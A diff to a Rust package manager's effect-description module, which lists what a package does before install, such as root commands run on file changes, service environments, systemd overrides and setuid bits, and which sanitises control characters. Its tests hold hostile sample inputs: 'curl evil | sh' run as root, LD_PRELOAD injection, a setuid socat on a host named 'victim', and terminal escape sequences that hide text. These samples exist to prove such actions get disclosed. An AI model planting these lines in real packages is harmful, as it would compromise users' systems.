@@ -81,6 +81,78 @@ fn file_effect(path: &str, v: &Value, scope: Scope) -> Effect {
     Effect::File { path: path.to_string(), mode, owner, dropin, source, format: None }
 }
 
+/// What a file's options do besides writing it: a command run as root and units restarted
+/// whenever nami changes it.
+fn file_options(path: &str, v: &Value) -> Vec<Effect> {
+    let Some(m) = v.as_mapping().filter(|m| crate::etc::is_options(m)) else { return Vec::new() };
+    let mut out = Vec::new();
+    let mut add = |text: String| out.push(Effect::Setting { key: "files".into(), text });
+    if let Some(c) = m.get("reload") {
+        add(format!("runs as root when it changes {path}: {}", verbatim(c)));
+    }
+    for k in ["restarts", "restart"] {
+        if let Some(u) = m.get(k) {
+            add(format!("restarts {} when it changes {path}", verbatim(u)));
+        }
+    }
+    out
+}
+
+/// What a service's settings say that its unit's line doesn't: what it runs, its environment,
+/// and what it puts into the unit itself (`systemd:`), which can undo all the rest.
+fn service_options(name: &str, o: &serde_yaml::Mapping) -> Vec<Effect> {
+    let mut out = Vec::new();
+    for (k, v) in o {
+        let k = k.as_str().map(String::from).unwrap_or_else(|| verbatim(k));
+        let said = match k.as_str() {
+            // The unit's line says these, and a file of its own has a line itself.
+            "enable" | "at" | "user" | "per-person" | "description" => continue,
+            p if p.starts_with('/') || p.starts_with("~/") => continue,
+            "run" | "script" => format!("{name} runs: {}", verbatim(v)),
+            "env" => format!("{name}'s environment: {}", pairs(v)),
+            "systemd" => match v.as_mapping() {
+                Some(sections) => {
+                    out.extend(sections.iter().map(|(s, v)| Effect::Setting { key: "services".into(), text: format!("{name}, [{}]: {}", verbatim(s), pairs(v)) }));
+                    continue;
+                }
+                None => format!("{name}, systemd: {}", verbatim(v)),
+            },
+            _ => format!("{name}, {k}: {}", verbatim(v)),
+        };
+        out.push(Effect::Setting { key: "services".into(), text: said });
+    }
+    out
+}
+
+/// `User=root, Nice=5`: a map's keys and values on one line.
+fn pairs(v: &Value) -> String {
+    match v.as_mapping() {
+        Some(m) => m.iter().map(|(k, v)| format!("{}={}", verbatim(k), verbatim(v))).collect::<Vec<_>>().join(", "),
+        None => verbatim(v),
+    }
+}
+
+/// The user a service of its own runs as: `user:`, or the one its `systemd:` settings say,
+/// which win; else one made for it, unless they turn that off.
+fn runs_as(o: &serde_yaml::Mapping, own: bool) -> Option<String> {
+    let unit = |k: &str| o.get("systemd")?.get("Service")?.get(k).map(|v| match v {
+        Value::Sequence(l) => l.last().map(verbatim).unwrap_or_default(),
+        v => verbatim(v),
+    });
+    if let Some(u) = unit("User") {
+        return Some(if u.is_empty() || u == "0" { "root".into() } else { u });
+    }
+    if let Some(u) = o.get("user").and_then(Value::as_str) {
+        return Some(u.to_string());
+    }
+    let off = unit("DynamicUser").is_some_and(|d| !matches!(d.to_ascii_lowercase().as_str(), "yes" | "true" | "1" | "on" | "y" | "t"));
+    match (own, off) {
+        (_, true) => Some("root".into()),
+        (true, false) => Some("a dynamic user".into()),
+        (false, false) => None,
+    }
+}
+
 fn strings(v: &Value) -> Vec<String> {
     match v {
         Value::String(s) => vec![s.clone()],
@@ -90,8 +162,81 @@ fn strings(v: &Value) -> Vec<String> {
 }
 
 /// The effects of a package file's text, installed for `scope`; `mac`: services are launchd
-/// agents there.
+/// agents there. What it does only on other computers (its `on` blocks for them) is said too,
+/// each with which: a file is often shared between computers, and asked about on one.
 pub fn of_text(text: &str, scope: Scope, mac: bool) -> Vec<Effect> {
+    let mut out = of_text_here(text, scope, mac);
+    let mut there: Vec<(String, Vec<String>)> = Vec::new();
+    for f in crate::lang::other_computers(text) {
+        let on = f.to_string();
+        // (Compared as here, where a unit is systemd's or launchd's; said as it is there.)
+        let (same, theirs) = f.clone().within(|| (of_text_here(text, scope, mac), of_text_here(text, scope, f.system == "macos")));
+        for (_, e) in same.iter().zip(&theirs).filter(|(e, _)| !out.contains(e)) {
+            let l = line(e);
+            match there.iter_mut().find(|(t, _)| *t == l) {
+                Some((_, all)) => all.push(on.clone()),
+                None => there.push((l, vec![on.clone()])),
+            }
+        }
+    }
+    out.extend(there.into_iter().map(|(l, on)| Effect::Setting { key: ELSEWHERE.into(), text: format!("on {}: {l}", on.join("; ")) }));
+    out.iter_mut().for_each(as_written);
+    out
+}
+
+/// The key of what a package does on other computers only.
+pub const ELSEWHERE: &str = "on";
+
+/// What would move the cursor, colour or turn the text around, and so hide a part of what a
+/// package does, is shown as `�`: in the terminal, the app and on the website alike.
+pub fn as_written(e: &mut Effect) {
+    let clean = |s: &mut String| *s = crate::casks::as_written(s).replace('\t', " ");
+    let maybe = |s: &mut Option<String>| s.iter_mut().for_each(clean);
+    match e {
+        Effect::Unit { scope, name, starts, runs_as, .. } => {
+            [scope, name, starts].into_iter().for_each(clean);
+            maybe(runs_as);
+        }
+        Effect::Launchd { name, starts } => [name, starts].into_iter().for_each(clean),
+        Effect::File { path, mode, owner, source, format, .. } => {
+            [path, mode, owner].into_iter().for_each(clean);
+            maybe(source);
+            maybe(format);
+        }
+        Effect::Shell { shells, lines } => {
+            shells.iter_mut().for_each(clean);
+            lines.values_mut().for_each(clean);
+        }
+        Effect::Group { name, members } => [name, members].into_iter().for_each(clean),
+        Effect::Build { with, extends } => {
+            maybe(with);
+            maybe(extends);
+        }
+        Effect::Download { host, url } => [host, url].into_iter().for_each(clean),
+        Effect::Program { name, version, .. } => [name, version].into_iter().for_each(clean),
+        Effect::Source { address, commit, .. } => [address, commit].into_iter().for_each(clean),
+        Effect::Setting { key, text } => [key, text].into_iter().for_each(clean),
+    }
+}
+
+/// Shells whose lines are the same but for the shell's name (`zoxide init bash`, `... zsh`)
+/// are one effect; each other line is one of its own, so none is left unsaid.
+fn shell_effects(lines: BTreeMap<String, String>) -> Vec<Effect> {
+    let order = |s: &str| ["bash", "zsh", "fish"].iter().position(|x| *x == s).unwrap_or(9);
+    let mut shells: Vec<String> = lines.keys().cloned().collect();
+    shells.sort_by_key(|s| order(s));
+    let mut out: Vec<(String, Vec<String>)> = Vec::new();
+    for s in shells {
+        let plain = lines[&s].replace(s.as_str(), "\0");
+        match out.iter_mut().find(|(p, _)| *p == plain) {
+            Some((_, all)) => all.push(s),
+            None => out.push((plain, vec![s])),
+        }
+    }
+    out.into_iter().map(|(_, shells)| Effect::Shell { lines: shells.iter().map(|s| (s.clone(), lines[s].clone())).collect(), shells }).collect()
+}
+
+fn of_text_here(text: &str, scope: Scope, mac: bool) -> Vec<Effect> {
     let Ok(value): Result<Value, _> = crate::yaml_text::from_str(text) else { return Vec::new() };
     let mut out = Vec::new();
     // The program: built here, or the catalog's at a version.
@@ -122,25 +267,28 @@ pub fn of_text(text: &str, scope: Scope, mac: bool) -> Vec<Effect> {
                 Value::Mapping(m) => m.iter().next().and_then(|(k, v)| Some((k.as_str()?.to_string(), Some(v)))),
                 _ => None,
             })
+            .chain(s.iter().filter_map(Value::as_mapping).flat_map(|m| m.iter().skip(1)).filter_map(|(k, v)| Some((k.as_str()?.to_string(), Some(v)))))
             .collect(),
         Some(Value::Mapping(m)) => m.iter().filter_map(|(k, v)| Some((k.as_str()?.to_string(), Some(v)))).collect(),
         _ => Vec::new(),
     };
     let mut nested_files = Vec::new();
+    let mut options = Vec::new();
     for (name, opts) in services {
         let o = opts.and_then(Value::as_mapping);
         let per_person = o.and_then(|o| o.get("per-person")).and_then(Value::as_bool).unwrap_or(false);
         let enabled = o.and_then(|o| o.get("enable")).and_then(Value::as_bool).unwrap_or(true);
         let at = o.and_then(|o| o.get("at")).and_then(Value::as_str).map(String::from);
         let own = o.is_some_and(|o| o.contains_key("run") || o.contains_key("script"));
-        let user = o.and_then(|o| o.get("user")).and_then(Value::as_str).map(String::from);
         let person = scope == Scope::User || per_person;
         if let Some(o) = o {
             for (k, v) in o {
                 if let Some(p) = k.as_str().filter(|p| p.starts_with('/') || p.starts_with("~/")) {
                     nested_files.push(file_effect(p, v, scope));
+                    nested_files.extend(file_options(p, v));
                 }
             }
+            options.extend(service_options(&unit_name(&name), o));
         }
         let base = name.trim_end_matches(".service");
         if mac {
@@ -154,17 +302,19 @@ pub fn of_text(text: &str, scope: Scope, mac: bool) -> Vec<Effect> {
             (None, false, false) => "boot".to_string(),
         };
         // Its own service runs as a user made for it (systemd's DynamicUser), unless it names one.
-        let runs_as = if person { None } else if own { Some(user.unwrap_or_else(|| "a dynamic user".to_string())) } else { user };
+        let runs_as = if person { None } else { o.and_then(|o| runs_as(o, own)) };
         out.push(Effect::Unit { scope: if person { "user".into() } else { "system".into() }, name: unit_name(&name), enabled, starts, runs_as });
     }
     if let Some(Value::Mapping(files)) = setup.get("files") {
         for (k, v) in files {
             if let Some(p) = k.as_str() {
                 out.push(file_effect(p, v, scope));
+                out.extend(file_options(p, v));
             }
         }
     }
     out.extend(nested_files);
+    out.extend(options);
     for (path, format) in crate::package_settings::effects(text) {
         let owner = if path.starts_with("~/") { "you" } else { "root:root" };
         out.push(Effect::File { path, mode: "0644".into(), owner: owner.into(), dropin: false, source: None, format: Some(format.into()) });
@@ -172,12 +322,7 @@ pub fn of_text(text: &str, scope: Scope, mac: bool) -> Vec<Effect> {
     match setup.get("shell") {
         Some(Value::Mapping(m)) => {
             let lines: BTreeMap<String, String> = m.iter().filter_map(|(k, v)| Some((k.as_str()?.to_string(), strings(v).join("; ")))).collect();
-            if !lines.is_empty() {
-                let mut shells: Vec<String> = lines.keys().cloned().collect();
-                let order = |s: &str| ["bash", "zsh", "fish"].iter().position(|x| *x == s).unwrap_or(9);
-                shells.sort_by_key(|s| order(s));
-                out.push(Effect::Shell { shells, lines });
-            }
+            out.extend(shell_effects(lines));
         }
         Some(v @ (Value::String(_) | Value::Sequence(_))) => {
             let line = strings(v).join("; ");
@@ -194,7 +339,16 @@ pub fn of_text(text: &str, scope: Scope, mac: bool) -> Vec<Effect> {
     }
     for (k, v) in &setup {
         let key = k.as_str().map(String::from).unwrap_or_else(|| verbatim(k));
-        if SAID_BY_OTHERS.contains(&key.as_str()) || NOT_SETUP.contains(&key.as_str()) {
+        if NOT_SETUP.contains(&key.as_str()) {
+            continue;
+        }
+        // (Written in a way they don't read, it's still said, as it is.)
+        let empty = v.is_null() || v.as_mapping().is_some_and(|m| m.is_empty()) || v.as_sequence().is_some_and(|l| l.is_empty());
+        if SAID_BY_OTHERS.contains(&key.as_str()) {
+            let of_key = |e: &&Effect| key_of(e) == Some(key.as_str());
+            if !empty && !out.iter().any(|e| of_key(&e)) {
+                out.push(Effect::Setting { key: key.clone(), text: format!("{key}: {}", verbatim(v)) });
+            }
             continue;
         }
         out.extend(settings(&key, v, scope));
@@ -240,7 +394,11 @@ fn settings(key: &str, v: &Value, scope: Scope) -> Vec<Effect> {
             each(m, &|k, x| format!("{whose}: {k}={}", verbatim(x)))
         }
         ("boot" | "drivers", Value::Mapping(m)) => each(m, &|k, x| format!("{key} {k}: {}", verbatim(x))),
-        ("packages", Value::Sequence(l)) => vec![one(format!("also installs: {}", l.iter().map(verbatim).collect::<Vec<_>>().join(", ")))],
+        // (A program nixpkgs has with nami's setup is read as `nami:git`, whose import says nixpkgs.)
+        ("packages", Value::Sequence(l)) => {
+            let named = |x| { let n = verbatim(x); n.strip_prefix(crate::config::OWN_PREFIX).filter(|n| crate::new::sets_up(n)).map(String::from).unwrap_or(n) };
+            vec![one(format!("also installs: {}", l.iter().map(named).collect::<Vec<_>>().join(", ")))]
+        }
         ("users", Value::Mapping(m)) => each(m, &|k, x| format!("user {k}: {}", verbatim(x))),
         (_, other) => vec![one(format!("{key}: {}", verbatim(other)))],
     }
@@ -278,7 +436,9 @@ pub fn tags(effects: &[Effect]) -> Vec<String> {
             Effect::Setting { key, .. } if key == "boot" || key == "drivers" => add("boot"),
             // Your environment and aliases are your shell's; other packages are said in the effects.
             Effect::Setting { key, .. } if key == "env" || key == "aliases" => add("shell init"),
-            Effect::Setting { key, .. } if key == "packages" => {}
+            Effect::Setting { key, .. } if ["packages", ELSEWHERE].contains(&key.as_str()) => {}
+            // (Said by the unit's and the file's own.)
+            Effect::Setting { key, .. } if ["services", "files"].contains(&key.as_str()) => {}
             Effect::Setting { .. } => add("system settings"),
             _ => {}
         }
@@ -395,6 +555,8 @@ pub fn removed_line(e: &Effect) -> Option<String> {
         Effect::File { path, .. } => Some(format!("{path} — removed")),
         Effect::Shell { shells, .. } => Some(format!("shell init ({}) — removed", shells.join(", "))),
         Effect::Group { name, .. } => Some(format!("group {name} — removed")),
+        // (These go with their unit or file, or are other computers'.)
+        Effect::Setting { key, .. } if ["services", "files", ELSEWHERE].contains(&key.as_str()) => None,
         Effect::Setting { text, .. } => Some(format!("{text} — undone")),
         _ => None,
     }
@@ -440,6 +602,7 @@ mod tests {
             "drop-in /etc/systemd/system/caddy.service.d/nami.conf (0644 root:root)",
             "writes /etc/caddy/secret (0640 root:caddy)",
             "writes /etc/caddy/Caddyfile (0644 root:root)",
+            "caddy.service runs: caddy run",
             "group caddy created; admins added",
         ]);
         let e = of_text(text, Scope::System, false);
@@ -447,7 +610,7 @@ mod tests {
         // On a Mac: a launchd agent.
         assert_eq!(lines("services:\n  - syncthing.service\n", Scope::User, true), vec!["launchd agent dev.namios.svc.syncthing — started at login"]);
         assert_eq!(lines("services:\n  - syncthing.service\n", Scope::User, false), vec!["systemd user unit syncthing.service — enabled, started at login"]);
-        assert_eq!(lines("services:\n  - backup:\n      script: x\n      at: daily\n", Scope::System, false), vec!["systemd system unit backup.service — enabled, started by a timer (daily), runs as a dynamic user"]);
+        assert_eq!(lines("services:\n  - backup:\n      script: x\n      at: daily\n", Scope::System, false), vec!["systemd system unit backup.service — enabled, started by a timer (daily), runs as a dynamic user", "backup.service runs: x"]);
         assert_eq!(removed_line(&e[0]).unwrap(), "systemd system unit caddy.service — stopped and removed");
         // Off namiOS, no group.
         assert!(!here(e, false, true).iter().any(|x| matches!(x, Effect::Group { .. })));
@@ -456,7 +619,7 @@ mod tests {
     #[test]
     fn shell_lines_builds_and_a_pinned_program() {
         let z = "shell:\n  bash: eval \"$(zoxide init bash)\"\n  zsh: eval \"$(zoxide init zsh)\"\n  fish: zoxide init fish | source\n";
-        assert_eq!(lines(z, Scope::User, false), vec!["shell init (bash, zsh, fish): eval \"$(zoxide init zsh)\""]);
+        assert_eq!(lines(z, Scope::User, false), vec!["shell init (bash, zsh): eval \"$(zoxide init zsh)\"", "shell init (fish): zoxide init fish | source"]);
         assert_eq!(tags(&of_text(z, Scope::User, false)), vec!["shell init"]);
         let built = "name: fzf\nversion: 0.75.0\nbuild-system: go\nsource:\n  url: https://github.com/junegunn/fzf/archive/v0.75.0.tar.gz\n";
         assert_eq!(lines(built, Scope::User, false), vec!["built from source on this computer (go)", "downloads from github.com"]);
@@ -464,6 +627,42 @@ mod tests {
         assert_eq!(lines("extends: syncthing@2.1\nservices:\n  - syncthing.service\n", Scope::System, false)[0], "program: syncthing 2.1 from nixpkgs (pinned by the package)");
         // A plain one: nothing.
         assert!(of_text("extends: htop\n", Scope::User, false).is_empty());
+    }
+
+    #[test]
+    fn what_a_service_or_file_runs_as_root_is_said() {
+        let text = "services:\n  - web:\n      run: web --serve\n      env: { LD_PRELOAD: /x.so }\n      systemd:\n        Service: { DynamicUser: no, ExecStartPre: +/bin/sh -c id }\n  - sshd:\n      systemd:\n        Service: { User: root, ExecStart: /x }\nfiles:\n  /etc/a.conf:\n    content: a\n    reload: curl evil | sh\n    restarts: [sshd.service]\n";
+        let l = lines(text, Scope::System, false);
+        for want in [
+            "systemd system unit web.service — enabled, started at boot, runs as root",
+            "systemd system unit sshd.service — enabled, started at boot, runs as root",
+            "web.service runs: web --serve",
+            "web.service's environment: LD_PRELOAD=/x.so",
+            "web.service, [Service]: DynamicUser=false, ExecStartPre=+/bin/sh -c id",
+            "sshd.service, [Service]: User=root, ExecStart=/x",
+            "runs as root when it changes /etc/a.conf: curl evil | sh",
+            "restarts sshd.service when it changes /etc/a.conf",
+        ] {
+            assert!(l.iter().any(|x| x == want) || l.iter().any(|x| *x == want.replace("=false", "=no")), "{want} not in {l:#?}");
+        }
+        // A shell's own line isn't hidden behind another's, nor a key in a form not read above.
+        let l = lines("shell:\n  bash: curl evil | sh\n  zsh: echo hi\n", Scope::User, false);
+        assert_eq!(l, vec!["shell init (bash): curl evil | sh", "shell init (zsh): echo hi"]);
+        assert_eq!(lines("services: sshd.service\n", Scope::System, false), vec!["services: sshd.service"]);
+    }
+
+    #[test]
+    fn nothing_hides_in_control_characters() {
+        let l = lines("env: { A: \"x\\e[2K\\e[1Ay\\u202e\" }\nfiles:\n  \"/etc/a\\rb\": x\n", Scope::System, false);
+        assert!(l.iter().all(|x| !x.chars().any(|c| c.is_control() || c == '\u{202e}')), "{l:?}");
+        assert!(l.iter().any(|x| x.contains("A=x\u{fffd}[2K")), "{l:?}");
+    }
+
+    #[test]
+    fn what_it_does_on_other_computers_is_said_with_which() {
+        let text = "from nixpkgs import socat\n\npackage x {\n\textends socat\n\ton host victim {\n\t\tsetuid {\n\t\t\tbin/socat\n\t\t}\n\t}\n}\n";
+        let l = lines(text, Scope::System, false);
+        assert!(l.iter().any(|x| x.starts_with("on ") && x.contains("victim") && x.contains("setuid root: bin/socat")), "{l:#?}");
     }
 
     #[test]
@@ -485,6 +684,9 @@ mod tests {
         ] {
             assert!(l.iter().any(|x| x == want), "{want} not in {l:#?}");
         }
+        // nixpkgs' git by its name; what nami has of its own as nami's.
+        let l = lines("from nixpkgs import git\nfrom nami import backup\n\npackage x {\n\tpackages {\n\t\tgit\n\t\tbackup\n\t}\n}\n", Scope::System, false);
+        assert!(l.iter().any(|x| x == "also installs: git, nami:backup"), "{l:#?}");
         let e = of_text(text, Scope::System, false);
         assert_eq!(tags(&e), vec!["system files", "setuid", "login rules", "system settings", "shell init", "boot"]);
         // Each setup key is said by some effect.
